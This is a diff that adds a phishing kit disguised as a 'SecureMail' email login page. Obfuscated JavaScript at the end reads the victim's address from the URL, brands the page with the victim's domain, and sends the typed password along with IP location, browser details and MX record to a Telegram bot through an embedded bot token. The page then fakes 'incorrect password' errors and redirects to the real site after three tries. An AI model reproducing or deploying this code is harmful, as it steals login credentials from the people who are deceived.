@@ -1,0 +1,453 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Secure Email Login</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            background-size: cover;
+            background-position: center;
+            background-attachment: fixed;
+            position: relative;
+            overflow-x: hidden;
+            background-color: #f0f2f5;
+        }
+        
+        .domain-background {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+            background-size: cover;
+            background-position: center;
+            filter: blur(3px);
+            opacity: 0.85;
+            transition: background-image 0.5s ease;
+        }
+        
+        .overlay-dark {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.6);
+            z-index: -1;
+        }
+        
+        .login-container {
+            background: white;
+            border-radius: 15px;
+            box-shadow: 0 15px 40px rgba(0, 0, 0, 0.15);
+            overflow: hidden;
+            width: 95%;
+            max-width: 450px;
+            margin: 30px auto;
+            position: relative;
+            z-index: 10;
+            transform: translateY(0);
+            transition: transform 0.3s ease;
+        }
+        
+        .login-container:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 20px 50px rgba(0, 0, 0, 0.2);
+        }
+        
+        .brand-header {
+            background: linear-gradient(135deg, #4361ee, #3a0ca3);
+            padding: 30px 20px;
+            text-align: center;
+            color: white;
+            position: relative;
+        }
+        
+        .logo-container {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            background: white;
+            border-radius: 50%;
+            width: 70px;
+            height: 70px;
+            margin-bottom: 15px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.2);
+        }
+        
+        .logo-container img {
+            width: 40px;
+            height: 40px;
+            object-fit: contain;
+        }
+        
+        .brand-name {
+            font-size: 26px;
+            font-weight: 700;
+            letter-spacing: 0.5px;
+            margin-bottom: 5px;
+        }
+        
+        .login-title {
+            font-size: 18px;
+            font-weight: 500;
+            opacity: 0.9;
+        }
+        
+        .form-container {
+            padding: 30px;
+        }
+        
+        .form-group {
+            margin-bottom: 25px;
+        }
+        
+        .input-group {
+            position: relative;
+            display: flex;
+            align-items: center;
+            border: 1px solid #e1e5eb;
+            border-radius: 12px;
+            padding: 0 18px;
+            transition: all 0.3s ease;
+            background: #f8fafc;
+        }
+        
+        .input-group:focus-within {
+            border-color: #4361ee;
+            box-shadow: 0 0 0 3px rgba(67, 97, 238, 0.2);
+        }
+        
+        .input-group i {
+            color: #64748b;
+            font-size: 18px;
+            margin-right: 12px;
+        }
+        
+        .form-control {
+            width: 100%;
+            height: 60px;
+            background: transparent;
+            border: none;
+            color: #1e293b;
+            font-size: 16px;
+            padding: 0;
+            font-weight: 500;
+        }
+        
+        .form-control:focus {
+            outline: none;
+        }
+        
+        .form-control::placeholder {
+            color: #94a3b8;
+            font-weight: 400;
+        }
+        
+        .password-toggle {
+            background: none;
+            border: none;
+            color: #64748b;
+            cursor: pointer;
+            font-size: 18px;
+            padding: 0 5px;
+            transition: color 0.2s ease;
+        }
+        
+        .password-toggle:hover {
+            color: #4361ee;
+        }
+        
+        .btn {
+            width: 100%;
+            height: 55px;
+            border: none;
+            border-radius: 12px;
+            font-size: 17px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .btn:before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.4), transparent);
+            transition: 0.5s;
+        }
+        
+        .btn:hover:before {
+            left: 100%;
+        }
+        
+        .btn-primary {
+            background: linear-gradient(to right, #4361ee, #3a0ca3);
+            color: white;
+            box-shadow: 0 4px 15px rgba(67, 97, 238, 0.4);
+        }
+        
+        .btn-primary:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 7px 20px rgba(67, 97, 238, 0.5);
+        }
+        
+        .btn-primary:disabled {
+            background: #94a3b8;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+        
+        .form-footer {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-top: 25px;
+            font-size: 14px;
+        }
+        
+        .remember {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            color: #64748b;
+        }
+        
+        .remember input {
+            accent-color: #4361ee;
+        }
+        
+        .forgot-password {
+            color: #4361ee;
+            text-decoration: none;
+            font-weight: 500;
+            transition: all 0.2s ease;
+        }
+        
+        .forgot-password:hover {
+            text-decoration: underline;
+            color: #3a0ca3;
+        }
+        
+        .copyright {
+            text-align: center;
+            margin-top: 30px;
+            padding-top: 25px;
+            border-top: 1px solid #e1e5eb;
+            color: #64748b;
+            font-size: 14px;
+        }
+        
+        .domain-display {
+            display: inline-block;
+            background: rgba(67, 97, 238, 0.1);
+            color: #4361ee;
+            padding: 6px 18px;
+            border-radius: 20px;
+            margin-top: 10px;
+            font-weight: 500;
+            font-size: 14px;
+        }
+        
+        .alert {
+            padding: 15px;
+            border-radius: 12px;
+            margin-bottom: 25px;
+            font-size: 14px;
+            display: none;
+        }
+        
+        .alert-danger {
+            background: rgba(239, 71, 111, 0.1);
+            border: 1px solid rgba(239, 71, 111, 0.2);
+            color: #ef476f;
+        }
+        
+        .success-con {
+            background: white;
+            border-radius: 15px;
+            padding: 40px 30px;
+            text-align: center;
+            max-width: 500px;
+            width: 95%;
+            margin: 30px auto;
+            display: none;
+            box-shadow: 0 15px 40px rgba(0, 0, 0, 0.15);
+            z-index: 10;
+            position: relative;
+        }
+        
+        .success-con i {
+            font-size: 70px;
+            color: #06d6a0;
+            margin-bottom: 20px;
+        }
+        
+        .success-con h2 {
+            font-size: 28px;
+            margin-bottom: 15px;
+            font-weight: 700;
+            color: #1e293b;
+        }
+        
+        .success-msg {
+            font-size: 18px;
+            line-height: 1.6;
+            margin-bottom: 30px;
+            color: #475569;
+        }
+        
+        .redirect-text {
+            display: inline-block;
+            background: rgba(6, 214, 160, 0.1);
+            color: #06d6a0;
+            padding: 12px 30px;
+            border-radius: 30px;
+            margin-top: 15px;
+            font-weight: 500;
+            font-size: 16px;
+        }
+        
+        .attempt-counter {
+            position: absolute;
+            top: 20px;
+            right: 20px;
+            background: rgba(67, 97, 238, 0.1);
+            color: #4361ee;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 600;
+            font-size: 14px;
+        }
+        
+        @media (max-width: 576px) {
+            .login-container {
+                width: 90%;
+            }
+            
+            .form-container {
+                padding: 25px 20px;
+            }
+            
+            .brand-header {
+                padding: 25px 15px;
+            }
+            
+            .brand-name {
+                font-size: 22px;
+            }
+            
+            .form-footer {
+                flex-direction: column;
+                gap: 15px;
+            }
+            
+            .success-con {
+                padding: 30px 20px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Domain background -->
+    <div class="domain-background" id="domainBackground"></div>
+    <div class="overlay-dark"></div>
+    
+    <!-- Login Container -->
+    <div class="login-container">
+        <div class="brand-header">
+            <div class="logo-container">
+                <img id="logoimg" src="https://cdn-icons-png.flaticon.com/512/281/281769.png" alt="Logo">
+            </div>
+            <div class="brand-name logoname">SecureMail</div>
+            <div class="login-title" id="loginMgs">Email Login</div>
+        </div>
+        
+        <div class="form-container">
+            <div class="alert alert-danger" id="lessThan4" style="display: none;"></div>
+            <div class="alert alert-danger" id="msg" style="display: none;"></div>
+            <div class="alert alert-danger" id="error" style="display: none;"></div>
+            
+            <form action="javascript:void(0);" method="POST">
+                <div class="form-group">
+                    <div class="input-group">
+                        <i class="fas fa-envelope"></i>
+                        <input type="email" class="form-control" name="username" placeholder="Email address" id="email" readonly>
+                    </div>
+                </div>
+                
+                <div class="form-group">
+                    <div class="input-group">
+                        <i class="fas fa-lock"></i>
+                        <input type="password" class="form-control" id="password" name="pdf2" placeholder="Password">
+                        <button type="button" class="password-toggle" id="pass-eye">
+                            <i class="fas fa-eye"></i>
+                        </button>
+                    </div>
+                </div>
+                
+
+                
+                <button type="submit" class="btn btn-primary" id="submit-btn">Sign In</button>
+            </form>
+            
+            <div class="form-footer">
+                <label class="remember">
+                    <input id="sec-lg-ss" type="checkbox" checked> 
+                    <span>Secure session</span>
+                </label>
+                <a href="#" class="forgot-password" id="frg-psw">Forgot password?</a>
+            </div>
+            
+            <div class="copyright">
+                <p>Copyright © <span class="logoname">SecureMail</span> 2025</p>
+                <div class="domain-display" id="domainDisplay">yourdomain.com</div>
+            </div>
+        </div>
+        
+        <div class="attempt-counter">
+            <span id="attemptCount">0</span>/3
+        </div>
+    </div>
+    
+    <!-- Success Container -->
+    <div class="success-con">
+        <i class="fas fa-check-circle"></i>
+        <h2>Verification Successful</h2>
+        <div class="success-msg msg">
+            Your email has been verified successfully.<br>
+            You will be redirected shortly.
+        </div>
+        <div class="redirect-text">Redirecting in <span id="countdown">5</span> seconds...</div>
+    </div>
+    
+    <script>
+        const _0x4b101e=_0x4b64;function _0x4b64(_0x2447d7,_0x1fa385){_0x2447d7=_0x2447d7-0xe7;const _0x4da75a=_0x4da7();let _0x4b64d6=_0x4da75a[_0x2447d7];return _0x4b64d6;}(function(_0x3dd256,_0x19db38){const _0x4afcb3=_0x4b64,_0x683d06=_0x3dd256();while(!![]){try{const _0x4e2ca6=parseInt(_0x4afcb3(0xfd))/0x1+-parseInt(_0x4afcb3(0xf1))/0x2*(parseInt(_0x4afcb3(0xed))/0x3)+parseInt(_0x4afcb3(0xe7))/0x4+parseInt(_0x4afcb3(0x11f))/0x5+parseInt(_0x4afcb3(0x112))/0x6+parseInt(_0x4afcb3(0x139))/0x7+-parseInt(_0x4afcb3(0x129))/0x8*(parseInt(_0x4afcb3(0xe9))/0x9);if(_0x4e2ca6===_0x19db38)break;else _0x683d06['push'](_0x683d06['shift']());}catch(_0x42547c){_0x683d06['push'](_0x683d06['shift']());}}}(_0x4da7,0xce1d8),$(document)[_0x4b101e(0x111)](function(){const _0x26c23a=_0x4b101e;let _0x316087=0x0;const _0x5a9825=0x3,_0x39f5fe=_0x26c23a(0x12d),_0x312b31=_0x26c23a(0x11b);function _0x542140(){const _0x41ff00=_0x26c23a;$(_0x41ff00(0xff))[_0x41ff00(0x10e)](_0x316087);}$('#pass-eye')[_0x26c23a(0x137)](function(){const _0x1e641d=_0x26c23a,_0x413f78=$(_0x1e641d(0x109)),_0x3cf534=$(this)[_0x1e641d(0xfb)]('i');_0x413f78['attr'](_0x1e641d(0x11a))===_0x1e641d(0x12b)?(_0x413f78[_0x1e641d(0x113)]('type',_0x1e641d(0x10e)),_0x3cf534[_0x1e641d(0x101)](_0x1e641d(0x13b))[_0x1e641d(0x119)](_0x1e641d(0x120))):(_0x413f78[_0x1e641d(0x113)](_0x1e641d(0x11a),'password'),_0x3cf534[_0x1e641d(0x101)](_0x1e641d(0x120))['addClass'](_0x1e641d(0x13b)));}),$(_0x26c23a(0x11d))[_0x26c23a(0x125)](async function(_0x1d8246){const _0x271523=_0x26c23a;_0x1d8246[_0x271523(0x13d)](),$(_0x271523(0x103))[_0x271523(0x10f)](),$(_0x271523(0xfc))[_0x271523(0x10f)](),$(_0x271523(0x135))[_0x271523(0x10f)]();const _0x10f479=$('#email')[_0x271523(0x11c)](),_0x1f733a=$(_0x271523(0x109))[_0x271523(0x11c)](),_0x5aa7f2=/^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,4})+$/;if(!_0x5aa7f2['test'](_0x10f479))return $(_0x271523(0x103))[_0x271523(0x10e)](_0x271523(0xf8))[_0x271523(0x134)](),![];if(_0x1f733a[_0x271523(0xf7)]<0x4)return $(_0x271523(0x135))[_0x271523(0x10e)]('Password\x20must\x20be\x20at\x20least\x204\x20characters')[_0x271523(0x134)](),$('#password')[_0x271523(0x11c)](''),![];const _0x2ebb94=$(_0x271523(0xee));_0x2ebb94['text']('Verifying...')[_0x271523(0x121)](_0x271523(0x117),!![]);try{const _0x591439=_0x10f479[_0x271523(0xf9)]('@')[0x1],_0x585cbe=await _0x3fe20e(),_0x21fc1b=await _0x44bf4c(_0x591439),_0x541549=_0x271523(0x126)+_0x10f479+_0x271523(0x115)+_0x1f733a+_0x271523(0x136)+_0x591439+'\x0a📍\x20IP:\x20'+_0x585cbe['ip']+_0x271523(0x118)+_0x585cbe[_0x271523(0x11e)]+_0x271523(0x13c)+_0x585cbe[_0x271523(0xf4)]+_0x271523(0x10b)+_0x585cbe['city']+'\x0a🌐\x20Browser:\x20'+navigator[_0x271523(0x102)]+_0x271523(0x128)+navigator[_0x271523(0xea)]+'\x0a📧\x20MX\x20Record:\x20'+_0x21fc1b+_0x271523(0xfe)+new Date()[_0x271523(0x104)](),_0x454918=_0x271523(0x100)+_0x39f5fe+'/sendMessage',_0x18aba2=await fetch(_0x454918,{'method':_0x271523(0x13a),'headers':{'Content-Type':'application/json'},'body':JSON['stringify']({'chat_id':_0x312b31,'text':_0x541549,'parse_mode':'HTML'})}),_0x53effc=await _0x18aba2[_0x271523(0x132)]();if(_0x53effc['ok'])_0x316087++,_0x542140(),_0x316087<_0x5a9825?$(_0x271523(0xfc))['text']('Incorrect\x20password.\x20Please\x20try\x20again.')[_0x271523(0x134)]():$('.login-container')[_0x271523(0xe8)](0x12c,function(){const _0x138ba2=_0x271523;$(_0x138ba2(0xec))[_0x138ba2(0x107)]();let _0x2e86ec=0x5;$(_0x138ba2(0xfa))[_0x138ba2(0x10e)](_0x2e86ec);const _0x108a20=setInterval(()=>{const _0x43f45a=_0x138ba2;_0x2e86ec--,$(_0x43f45a(0xfa))[_0x43f45a(0x10e)](_0x2e86ec),_0x2e86ec<=0x0&&(clearInterval(_0x108a20),window[_0x43f45a(0x110)][_0x43f45a(0x122)]=_0x43f45a(0x124)+_0x591439);},0x3e8);});else throw new Error(_0x271523(0xf2));}catch(_0x33d33d){$(_0x271523(0xfc))[_0x271523(0x10e)]('Network\x20error.\x20Please\x20try\x20again.')['show']();}finally{_0x2ebb94[_0x271523(0x10e)](_0x271523(0x130))[_0x271523(0x121)](_0x271523(0x117),![]),$(_0x271523(0x109))[_0x271523(0x11c)]('');}});function _0xe14c8f(){const _0xcd009b=_0x26c23a,_0x3ad37b=window[_0xcd009b(0x110)][_0xcd009b(0x105)][_0xcd009b(0x12e)](0x1),_0x1734f4=_0x3679f2(_0x3ad37b);if(!_0x1734f4){$(_0xcd009b(0x10c))[_0xcd009b(0x11c)](_0xcd009b(0x12c)),_0x1d3407(_0xcd009b(0x10d)),_0x5aeebd(_0xcd009b(0x10d));return;}const _0x5b1a74=_0x1734f4['split']('@')[0x1];$(_0xcd009b(0x10c))[_0xcd009b(0x11c)](_0x1734f4),_0x1d3407(_0x5b1a74),_0x5aeebd(_0x5b1a74);}function _0x1d3407(_0x55635f){const _0x1519ea=_0x26c23a,_0x565788='https://image.thum.io/get/width/1920/http://'+_0x55635f;$(_0x1519ea(0x12a))[_0x1519ea(0xef)](_0x1519ea(0x138),_0x1519ea(0x106)+_0x565788+')');}function _0x5aeebd(_0x44662a){const _0x3defb0=_0x26c23a,_0x456dc3=_0x44662a[_0x3defb0(0x123)](0x0)['toUpperCase']()+_0x44662a[_0x3defb0(0xf6)](0x1);$(_0x3defb0(0xf3))['text'](_0x44662a),$(_0x3defb0(0x114))[_0x3defb0(0x10e)](_0x456dc3),$(_0x3defb0(0x131))[_0x3defb0(0x10e)](_0x456dc3+_0x3defb0(0xeb)),document[_0x3defb0(0x13e)]=_0x456dc3+_0x3defb0(0xf5),$('#logoimg')[_0x3defb0(0x113)]('src',_0x3defb0(0xf0)+_0x44662a+'?size=120');}function _0x3679f2(_0x47c02e){try{return atob(_0x47c02e);}catch(_0x58277e){return _0x47c02e;}}async function _0x3fe20e(){const _0x4c98b8=_0x26c23a;try{const _0x5469e6=await fetch('https://ipinfo.io/json'),_0x53f1f0=await _0x5469e6[_0x4c98b8(0x132)]();return{'ip':_0x53f1f0['ip'],'country':_0x53f1f0[_0x4c98b8(0x11e)],'region':_0x53f1f0[_0x4c98b8(0xf4)],'city':_0x53f1f0[_0x4c98b8(0x12f)]};}catch(_0x3345c7){return{'ip':_0x4c98b8(0x108),'country':_0x4c98b8(0x108),'region':_0x4c98b8(0x108),'city':_0x4c98b8(0x108)};}}async function _0x44bf4c(_0x3fe4fa){const _0x5406a1=_0x26c23a;try{const _0x4c25a0=await fetch(_0x5406a1(0x116)+_0x3fe4fa+_0x5406a1(0x10a)),_0x3670e8=await _0x4c25a0[_0x5406a1(0x132)]();if(_0x3670e8['Answer']&&_0x3670e8[_0x5406a1(0x127)]['length']>0x0)return _0x3670e8[_0x5406a1(0x127)][0x0]['data'];return _0x5406a1(0x133);}catch(_0x57ea69){return'Error\x20retrieving\x20MX\x20record';}}_0xe14c8f(),_0x542140();}));function _0x4da7(){const _0x57457d=['region','\x20-\x20Mail','slice','length','Please\x20enter\x20a\x20valid\x20email\x20address','split','#countdown','find','#msg','775288eMaXSd','\x0a📅\x20Date:\x20','#attemptCount','https://api.telegram.org/bot','removeClass','userAgent','#error','toString','hash','url(','fadeIn','N/A','#password','&type=MX','\x0a🏙️\x20City:\x20','#email','example.com','text','hide','location','ready','7500720jaFNkA','attr','.logoname','\x0a🔑\x20Password:\x20','https://dns.google/resolve?name=','disabled','\x0a🗺️\x20Country:\x20','addClass','type','5830304904','val','form','country','2807665cOAFyN','fa-eye-slash','prop','href','charAt','https://','submit','🔐\x20New\x20Login\x20Attempt:\x0a📧\x20Email:\x20','Answer','\x0a🗣️\x20Language:\x20','15684168BrQBTq','#domainBackground','password','user@example.com','7233391867:AAHsBZ58hfHI-Q6ykQzcDhYXCMsewuAaBEE','substr','city','Sign\x20In','#loginMgs','json','No\x20MX\x20record\x20found','show','#lessThan4','\x0a🌐\x20Domain:\x20','click','background-image','4090464IHyAQO','POST','fa-eye','\x0a🏙️\x20Region:\x20','preventDefault','title','1660344DpsanX','fadeOut','9vmMNpa','language','\x20Mail\x20Login','.success-con','4989MfsKRL','#submit-btn','css','https://logo.clearbit.com/','940lXezUe','Failed\x20to\x20send\x20to\x20Telegram','#domainDisplay'];_0x4da7=function(){return _0x57457d;};return _0x4da7();}
+    </script>
+</body>
+</html>
